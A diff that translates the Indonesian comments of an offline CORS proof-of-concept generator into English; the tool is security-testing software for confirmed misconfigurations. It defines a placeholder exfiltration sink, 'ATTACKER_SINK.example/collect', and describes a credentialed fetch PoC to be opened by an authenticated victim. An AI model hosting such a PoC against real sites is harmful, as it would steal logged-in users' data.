@@ -1,24 +1,24 @@
-"""[SAFETY: read-only, NOL jaringan] cors_poc_gen — generator PoC-HTML CORS
-dari temuan CORS yang SUDAH terkonfirmasi (CWE-942). TIDAK mengirim apa pun.
+"""[SAFETY: read-only, ZERO network] cors_poc_gen — CORS PoC-HTML generator
+from CORS findings that are ALREADY confirmed (CWE-942). Sends NOTHING.
 
-Konsep CORS misconfiguration (origin reflection + Allow-Credentials) — dibangun
-FROM SCRATCH, stdlib murni, offline.
+CORS misconfiguration concepts (origin reflection + Allow-Credentials) — built
+FROM SCRATCH, pure stdlib, offline.
 
-Ceruk vs modul lain (anti-duplikasi):
-  - `skills/cors_checker.py` = deteksi LIVE (kirim Origin, baca header). Tool
-    ini OFFLINE: mengubah temuan terkonfirmasi menjadi PoC-HTML yang bisa
-    direproduksi; eksekusi di browser korban = next-step (LIVE), bukan di sini.
+Niche vs other modules (anti-duplication):
+  - `skills/cors_checker.py` = LIVE detection (sends Origin, reads headers). This tool
+    is OFFLINE: it turns confirmed findings into a reproducible PoC-HTML;
+    execution in the victim's browser = next step (LIVE), not here.
 
-"Kejar sampai verdict": refleksi origin + Allow-Credentials:true => L1 LEAD
-`lab_only` dengan PoC `fetch(credentials:'include')` lengkap (next-step =
-host PoC, buka sebagai korban terautentikasi). Wildcard `*` + credentials =>
-L0 (browser MEMBLOKIR kombinasi itu). ACAO terkunci ke origin tetap => L0.
+"Chase to a verdict": origin reflection + Allow-Credentials:true => L1 LEAD
+`lab_only` with a complete `fetch(credentials:'include')` PoC (next step =
+host the PoC, open it as an authenticated victim). Wildcard `*` + credentials =>
+L0 (browsers BLOCK that combination). ACAO locked to a fixed origin => L0.
 
-Input -> mekanisme -> output:
-  - Input : --url <endpoint>; --acao <nilai Access-Control-Allow-Origin yang
-            teramati>; --acac (flag = Allow-Credentials:true); --origin
-            <origin penyerang; default https://attacker.example>.
-  - Output: JSON kontrak; --out; --fail-on. Exit 0/1/2.
+Input -> mechanism -> output:
+  - Input : --url <endpoint>; --acao <observed Access-Control-Allow-Origin
+            value>; --acac (flag = Allow-Credentials:true); --origin
+            <attacker origin; default https://attacker.example>.
+  - Output: contract JSON; --out; --fail-on. Exit 0/1/2.
 """
 from __future__ import annotations
 
@@ -32,7 +32,7 @@ from findings import make_finding, write_findings  # noqa: E402
 
 SCHEMA = "cyphron.cors-poc-gen/1"
 TOOL = "cors-poc-gen"
-SINK = "https://ATTACKER_SINK.example/collect"   # placeholder jinak
+SINK = "https://ATTACKER_SINK.example/collect"   # benign placeholder
 
 
 def _poc_html(url: str, with_creds: bool) -> str:
@@ -54,7 +54,7 @@ def analyze(url: str, acao: str, acac: bool, origin: str) -> dict:
     acao = (acao or "").strip()
     origin = (origin or "https://attacker.example").strip()
     if not url or not acao:
-        raise ValueError("--url dan --acao wajib")
+        raise ValueError("--url and --acao are required")
     findings: list[dict] = []
     reflected = acao == origin
     wildcard = acao == "*"
